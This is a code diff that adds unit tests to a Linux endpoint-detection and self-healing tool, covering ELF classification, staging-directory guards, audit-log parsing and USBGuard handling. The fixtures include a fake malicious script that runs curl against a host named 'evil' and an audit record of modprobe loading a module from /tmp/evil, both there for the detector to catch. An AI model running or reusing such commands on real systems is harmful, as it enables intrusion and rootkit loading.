@@ -2627,5 +2627,249 @@ class TestLocalFirstTriageAndLinuxAwareness(unittest.TestCase):
             self.assertTrue(any("58f:6366/usb" in (g.get("attempted_action") or "") for g in gaps))
 
 
+class TestRudimentaryOSGuards(unittest.TestCase):
+    def test_elf_et_core_apport_dump_ignored_while_real_elf_caught(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            edr = KernelEDREngine(DummyLogger(), {"kernel_edr": {"enabled": True}})
+
+            # Little-endian 64-bit ELF ET_CORE (e_type == 4 at offset 16..18), non-executable (0600)
+            core_header = b"\x7fELF\x02\x01\x01\x00" + (b"\x00" * 8) + b"\x04\x00" + (b"\x00" * 32)
+            core_path = os.path.join(tmp, "apport_core_abc123")
+            with open(core_path, "wb") as f:
+                f.write(core_header)
+            os.chmod(core_path, 0o600)
+            self.assertFalse(edr._is_elf_or_script_executable(core_path))
+
+            # If someone sets +x on an ET_CORE file, still treat as suspicious
+            os.chmod(core_path, 0o755)
+            self.assertTrue(edr._is_elf_or_script_executable(core_path))
+
+            # Real ET_EXEC (e_type == 2) and ET_DYN (e_type == 3) MUST still be detected even at 0644
+            exec_header = b"\x7fELF\x02\x01\x01\x00" + (b"\x00" * 8) + b"\x02\x00" + (b"\x00" * 32)
+            exec_path = os.path.join(tmp, "implant_exec")
+            with open(exec_path, "wb") as f:
+                f.write(exec_header)
+            os.chmod(exec_path, 0o644)
+            self.assertTrue(edr._is_elf_or_script_executable(exec_path))
+
+    def test_mkinitramfs_vbox_and_pip_uninstall_staging_guards(self):
+        import shutil
+        from sentinel_modules import kernel_edr
+
+        edr = KernelEDREngine(DummyLogger(), {"kernel_edr": {"enabled": True}})
+        edr._root_uid = os.getuid()
+
+        # 1. Root-owned mkinitramfs staging allowed; world-writable or wrong-owner rejected
+        mk_dir = "/var/tmp/mkinitramfs_Unit01"
+        if os.path.exists(mk_dir):
+            shutil.rmtree(mk_dir)
+        os.makedirs(mk_dir, mode=0o755)
+        try:
+            os.chmod(mk_dir, 0o755)
+            init_file = os.path.join(mk_dir, "init")
+            with open(init_file, "w", encoding="utf-8") as f:
+                f.write("#!/bin/sh\nexec /bin/true\n")
+            os.chmod(init_file, 0o755)
+            self.assertTrue(edr._is_root_temp_build_staging_file(init_file))
+
+            # World-writable staging root MUST be rejected
+            os.chmod(mk_dir, 0o777)
+            self.assertFalse(edr._is_root_temp_build_staging_file(init_file))
+
+            # Wrong owner MUST be rejected
+            os.chmod(mk_dir, 0o755)
+            edr._root_uid = os.getuid() + 1
+            self.assertFalse(edr._is_root_temp_build_staging_file(init_file))
+            edr._root_uid = os.getuid()
+        finally:
+            shutil.rmtree(mk_dir, ignore_errors=True)
+
+        # 2. Strict 0700 pip-uninstall console script allowed; malicious script or ELF rejected
+        pip_dir = "/tmp/pip-uninstall-unit1234"
+        if os.path.exists(pip_dir):
+            shutil.rmtree(pip_dir)
+        os.makedirs(pip_dir, mode=0o700)
+        try:
+            os.chmod(pip_dir, 0o700)
+            good_pip = os.path.join(pip_dir, "pip3")
+            with open(good_pip, "w", encoding="utf-8") as f:
+                f.write("#!/opt/sentinel-healer/venv/bin/python\nimport sys\nfrom pip._internal.cli.main import main\nsys.exit(main())\n")
+            os.chmod(good_pip, 0o755)
+            self.assertTrue(edr._is_pip_uninstall_temp_file(good_pip))
+
+            edr._handle_inotify_event({
+                "path": good_pip,
+                "base_path": pip_dir,
+                "name": "pip3",
+                "mask": kernel_edr.IN_MOVED_TO,
+                "is_dir": False,
+                "is_temp": True,
+            })
+            self.assertEqual(edr.drain_realtime_findings(), [])
+
+            # Malicious script with curl/subprocess MUST be rejected
+            bad_pip = os.path.join(pip_dir, "evil_pip")
+            with open(bad_pip, "w", encoding="utf-8") as f:
+                f.write("#!/usr/bin/env python3\nimport subprocess, sys\nsubprocess.run(['curl', 'http://evil'])\nsys.exit(0)\n")
+            os.chmod(bad_pip, 0o755)
+            self.assertFalse(edr._is_pip_uninstall_temp_file(bad_pip))
+
+            # Group/world accessible pip-uninstall dir MUST be rejected
+            os.chmod(pip_dir, 0o755)
+            self.assertFalse(edr._is_pip_uninstall_temp_file(good_pip))
+        finally:
+            shutil.rmtree(pip_dir, ignore_errors=True)
+
+    def test_routine_root_modprobe_and_failed_pycache_suppressed_while_attacks_caught(self):
+        edr = KernelEDREngine(DummyLogger(), {"kernel_edr": {"enabled": True}})
+        lines = [
+            # Routine root modprobe finit_module -> suppressed
+            'type=SYSCALL msg=audit(1796520001.100:201): arch=c000003e syscall=313 success=yes pid=5001 uid=0 auid=4294967295 comm="modprobe" exe="/usr/bin/kmod" key="sentinel_kmod"',
+            # Suspicious modprobe with custom -d dir -> MUST alert
+            'type=SYSCALL msg=audit(1796520002.100:202): arch=c000003e syscall=313 success=yes pid=5002 uid=0 auid=1000 comm="modprobe" exe="/usr/bin/kmod" key="sentinel_kmod"',
+            'type=EXECVE msg=audit(1796520002.100:202): argc=4 a0="modprobe" a1="-d" a2="/tmp/evil" a3="rk"',
+            # Raw init_module (syscall=175) -> MUST alert
+            'type=SYSCALL msg=audit(1796520003.100:203): arch=c000003e syscall=175 success=yes pid=5003 uid=0 auid=1000 comm="modprobe" exe="/usr/bin/kmod" key="sentinel_kmod"',
+            # Failed non-root python __pycache__ write -> suppressed
+            'type=SYSCALL msg=audit(1796520004.100:204): arch=c000003e syscall=257 success=no pid=5004 uid=1000 auid=1000 comm="python3" exe="/usr/bin/python3.14" key="sentinel_selfdefense"',
+            'type=PATH msg=audit(1796520004.100:204): item=0 name="/opt/sentinel-healer/sentinel_modules/__pycache__/kernel_edr.cpython-314.pyc.1234"',
+            # Real tampering on a .py module -> MUST alert
+            'type=SYSCALL msg=audit(1796520005.100:205): arch=c000003e syscall=257 success=yes pid=5005 uid=0 auid=1000 comm="python3" exe="/usr/bin/python3.14" key="sentinel_selfdefense"',
+            'type=PATH msg=audit(1796520005.100:205): item=0 name="/opt/sentinel-healer/sentinel_modules/kernel_edr.py"',
+        ]
+        findings = edr.parse_audit_lines(lines)
+        kmod_events = [f for f in findings if f["code"] == "EDR_KERNEL_MODULE_ACTIVITY"]
+        tamper_events = [f for f in findings if f["code"] == "EDR_SENTINEL_TAMPERING"]
+        # Only event 202 (deduped by component with 203 -> at least 1 kmod alert; routine 201 suppressed)
+        self.assertEqual(len(kmod_events), 1)
+        self.assertEqual(kmod_events[0]["metadata"]["audit_event_id"], "202")
+        self.assertEqual(len(tamper_events), 1)
+        self.assertEqual(tamper_events[0]["metadata"]["file_path"], "/opt/sentinel-healer/sentinel_modules/kernel_edr.py")
+
+    def test_restart_service_only_resets_failed_when_unit_failed_and_sysctl_persists(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            cfg = {
+                "global": {"state_file": os.path.join(tmp, "state.json")},
+                "local_sentinel": {
+                    "remediation": {"allowed_service_restarts": ["ufw.service"]},
+                },
+            }
+            logger = DummyLogger()
+            executor = self_healer.SafeExecutor(logger, dry_run=False, auto_yes=True)
+            eng = self_healer.LocalSentinelEngine(executor, logger, cfg)
+
+            called_actions = []
+
+            def fake_run_rem(action_name, cmd, target, is_destructive=False):
+                called_actions.append(action_name)
+                return self_healer.RemediationResult(action_name, target, True, False, True, "ok")
+
+            anom_inactive = self_healer.Anomaly(
+                domain="local",
+                component="service:ufw.service",
+                severity=self_healer.Severity.MEDIUM,
+                code="SERVICE_NOT_ACTIVE",
+                description="Unit ufw.service state is 'inactive' (failed=False)",
+                remediation_action="restart_service",
+                metadata={"service": "ufw.service", "state": "inactive", "is_failed": False},
+            )
+            with mock.patch.object(executor, "run_remediation", side_effect=fake_run_rem), mock.patch.object(
+                executor, "run_read_only", return_value=(0, "active\n", "")
+            ):
+                eng.remediate_anomaly(anom_inactive)
+            self.assertNotIn("reset_failed_ufw.service", called_actions)
+            self.assertIn("restart_ufw.service", called_actions)
+
+            # Sysctl persistence writes and updates idempotently
+            sysctl_conf = os.path.join(tmp, "99-sentinel-hardening.conf")
+            self.assertTrue(eng._persist_sysctl_hardening("net.ipv4.conf.all.rp_filter", "1", conf_path=sysctl_conf))
+            self.assertTrue(eng._persist_sysctl_hardening("net.ipv4.conf.all.accept_redirects", "0", conf_path=sysctl_conf))
+            self.assertTrue(eng._persist_sysctl_hardening("net.ipv4.conf.all.rp_filter", "2", conf_path=sysctl_conf))
+            with open(sysctl_conf, "r", encoding="utf-8") as f:
+                content = f.read()
+            self.assertIn("net.ipv4.conf.all.rp_filter = 2", content)
+            self.assertNotIn("net.ipv4.conf.all.rp_filter = 1", content)
+            self.assertIn("net.ipv4.conf.all.accept_redirects = 0", content)
+
+    def test_usbguard_blocked_allowlist_hint_and_redundant_block_skipped_and_transient_udp_rechecked(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            cfg = {
+                "global": {"state_file": os.path.join(tmp, "state.json")},
+                "local_sentinel": {
+                    "peripherals": {"audit_usbguard": True, "allowed_usb_ids": ["0a5c:4500"]},
+                    "process_guard": {"allowed_listening_ports": [22, 80, 443]},
+                },
+                "ai_advisor": {
+                    "enabled": True,
+                    "provider": "ollama_only",
+                    "auto_execute_advice": True,
+                    "auto_execute_max_risk": "high",
+                    "auto_execute_min_confidence": 0.7,
+                    "pending_advice_file": os.path.join(tmp, "pending.json"),
+                },
+            }
+            logger = DummyLogger()
+            executor = self_healer.SafeExecutor(logger, dry_run=False, auto_yes=True)
+            eng = self_healer.LocalSentinelEngine(executor, logger, cfg)
+
+            # 1. USBGuard blocked device already in allowed_usb_ids gets MEDIUM + via-port hint
+            blocked_line = '28: block id 0a5c:4500 serial "" name "BCM2046B1" hash "abc=" via-port "3-1.5" with-interface 09:00:00'
+
+            def fake_usb_ro(cmd):
+                if cmd == ["lsusb"]:
+                    return 0, "", ""
+                if cmd[:2] == ["systemctl", "is-active"]:
+                    return 0, "active\n", ""
+                if cmd[:2] == ["usbguard", "list-devices"]:
+                    return 0, blocked_line + "\n", ""
+                return 0, "", ""
+
+            with mock.patch("shutil.which", return_value="/usr/bin/usbguard"), mock.patch.object(
+                executor, "run_read_only", side_effect=fake_usb_ro
+            ):
+                usb_anoms = eng.check_peripherals()
+            self.assertEqual(len(usb_anoms), 1)
+            self.assertEqual(usb_anoms[0].component, "usbguard:blocked:0a5c:4500")
+            self.assertEqual(usb_anoms[0].severity, self_healer.Severity.MEDIUM)
+            self.assertTrue(usb_anoms[0].metadata["in_sentinel_allowlist"])
+
+            # 2. AI Advisor skips redundant `usbguard block-device` on USBGUARD_DEVICE_BLOCKED
+            advisor = self_healer.AIAdvisorEngine(executor, logger, cfg)
+            reply = {
+                "root_cause": "Already blocked",
+                "confidence": 0.9,
+                "risk_level": "low",
+                "diagnostic_commands": ["usbguard list-devices"],
+                "remediation_commands": ["usbguard block-device 28"],
+                "suggested_config_rule": None,
+                "verdict": "policy_drift",
+                "escalate_to_cloud": False,
+                "escalation_reason": None,
+                "knowledge_gap": None,
+            }
+            with mock.patch.object(advisor, "_fetch_journald_lines", return_value=""), mock.patch.object(
+                advisor, "_consult_ollama", return_value=reply
+            ), mock.patch.object(executor, "run_remediation") as mock_rem:
+                res_list = advisor.consult(usb_anoms)
+            mock_rem.assert_not_called()
+            self.assertTrue(res_list[0]["execution_results"][0].get("skipped"))
+
+            # 3. Vanished transient unattributed ephemeral UDP socket is ignored on recheck
+            ss_initial = "udp   UNCONN 0 0 0.0.0.0:52238 0.0.0.0:*\n"
+
+            def fake_ss_transient(cmd):
+                if cmd == ["ss", "-tulnp"]:
+                    return 0, ss_initial, ""
+                if cmd[:2] == ["ss", "-ulnp"]:
+                    return 0, "State Recv-Q Send-Q Local Address:Port Peer Address:Port Process\n", ""
+                return 0, "", ""
+
+            with mock.patch("os.listdir", return_value=[]), mock.patch.object(
+                executor, "run_read_only", side_effect=fake_ss_transient
+            ):
+                port_anoms = eng.check_processes_and_ports()
+            self.assertEqual(port_anoms, [])
+
+
 if __name__ == "__main__":
     unittest.main()
